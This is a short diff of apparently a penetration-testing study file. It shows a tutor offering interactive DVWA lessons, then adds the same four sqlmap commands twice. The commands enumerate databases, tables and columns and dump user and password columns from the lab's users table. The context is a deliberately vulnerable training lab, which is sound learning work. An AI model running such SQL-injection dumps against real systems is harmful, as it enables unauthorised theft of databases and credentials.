@@ -1347,3 +1347,32 @@ I want to teach you interactively, one vulnerability at a time. For each module,
 - How to document screenshots and findings.
 - How to fix the vulnerability.
 One question before we start: Have you installed DVWA on your Kali/VirtualBox environment, or do you currently have only OWASP Juice Shop?
+
+
+
+
+
+# 1. List databases
+sudo sqlmap -r request --dbs
+
+# 2. List tables
+sudo sqlmap -r request -D dvwa --tables
+
+# 3. List columns
+sudo sqlmap -r request -D dvwa -T users --columns
+
+# 4. Dump selected columns from lab table
+sudo sqlmap -r request -D dvwa -T users -C user,password --dump
+
+
+# 1. List databases
+sudo sqlmap -r request --dbs
+
+# 2. List tables
+sudo sqlmap -r request -D dvwa --tables
+
+# 3. List columns
+sudo sqlmap -r request -D dvwa -T users --columns
+
+# 4. Dump selected columns from lab table
+sudo sqlmap -r request -D dvwa -T users -C user,password --dump
